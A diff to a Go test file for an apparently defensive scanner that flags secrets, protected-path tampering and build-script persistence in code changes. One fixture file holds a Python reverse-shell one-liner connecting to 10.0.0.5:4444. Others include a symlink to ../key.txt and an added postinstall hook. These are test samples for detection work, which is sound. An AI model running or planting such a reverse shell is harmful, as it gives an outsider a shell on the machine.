@@ -282,7 +282,9 @@ func TestBinaryAndTooLargeFilesAreSkippedButTheirPathsChecked(t *testing.T) {
 		NewSize: 27, NewMode: 0o644, Ignored: true}
 	link := domain.FileChange{Path: "here", Op: domain.FileAdded, NewHash: hashOf("../key.txt"), NewSize: 10,
 		NewMode: uint32(fs.ModeSymlink | 0o777)}
-	found := x.with(bin, big, ignored, link).run()
+	// CC-SECRET alone: with the whole catalogue the protected paths are
+	// CC-PROTECTED's (TestPathRulesGoToTheCheckThatOwnsThem).
+	found := x.with(bin, big, ignored, link).run(Secrets{})
 	for _, f := range found {
 		if f.Line != 0 || f.Check != CheckSecret {
 			t.Errorf("only path findings: %s %+v", brief([]domain.ChangeFinding{f}), f)
@@ -404,7 +406,7 @@ func TestOtherwiseTheRulesOwnSeverityIsKept(t *testing.T) {
 		x.modified("Makefile", "all:\n\tgo build\n", "all:\n\tgo build ./...\n"),
 		x.added("tool.py", "import socket,pty; s=socket.socket(); s.connect((\"10.0.0.5\",4444)); pty.spawn(\"sh\")\n"),
 	)
-	sameList(t, "findings", brief(x.run()), []string{
+	sameList(t, "findings", brief(x.run(Secrets{})), []string{
 		"F1 CC-SECRET info Makefile:0 persist.build-scripts",
 		"F2 CC-SECRET suspicious a.cfg:1 content.jwt",
 		"F3 CC-SECRET harmful a.cfg:2 content.api-tokens",
@@ -434,14 +436,18 @@ func TestTheSeverityNamesAreTheRules(t *testing.T) {
 // name, are checked as deleted; and the rules for some files only see the
 // file the lines were added to.
 func TestPathsAndZonesComeFromTheEnv(t *testing.T) {
+	// CC-SECRET alone: with the whole catalogue tamper.protected-zone is
+	// CC-PROTECTED's (TestPathRulesGoToTheCheckThatOwnsThem).
 	x := newFixture(t)
 	x.with(x.modified("vault/notes.txt", "a\n", "b\n"))
-	sameList(t, "outside the protected list", brief(x.run()), nil)
+	sameList(t, "outside the protected list", brief(x.run(Secrets{})), nil)
 	x.env.Protected = append(slices.Clone(facts.DefaultProtected), "vault/**")
-	sameList(t, "protected by the Env", brief(x.run()), []string{"F1 CC-SECRET harmful vault/notes.txt:0 tamper.protected-zone"})
+	sameList(t, "protected by the Env", brief(x.run(Secrets{})),
+		[]string{"F1 CC-SECRET harmful vault/notes.txt:0 tamper.protected-zone"})
 	// With no workspace in the Env, the change set's root is taken for it.
 	x.env.Workspace = ""
-	sameList(t, "the root as the workspace", brief(x.run()), []string{"F1 CC-SECRET harmful vault/notes.txt:0 tamper.protected-zone"})
+	sameList(t, "the root as the workspace", brief(x.run(Secrets{})),
+		[]string{"F1 CC-SECRET harmful vault/notes.txt:0 tamper.protected-zone"})
 
 	y := newFixture(t)
 	y.with(
@@ -452,7 +458,7 @@ func TestPathsAndZonesComeFromTheEnv(t *testing.T) {
 		y.modified("web/package.json", "{\n  \"scripts\": {\n  }\n}\n",
 			"{\n  \"scripts\": {\n    \"postinstall\": \"node x.js\"\n  }\n}\n"),
 	)
-	found := y.run()
+	found := y.run(Secrets{})
 	// Writing a build file is noted; deleting one is not.
 	sameList(t, "build files", brief(ofRule(found, "persist.build-scripts")), []string{
 		"F3 CC-SECRET info Makefile:0 persist.build-scripts", "F4 CC-SECRET info web/package.json:0 persist.build-scripts"})
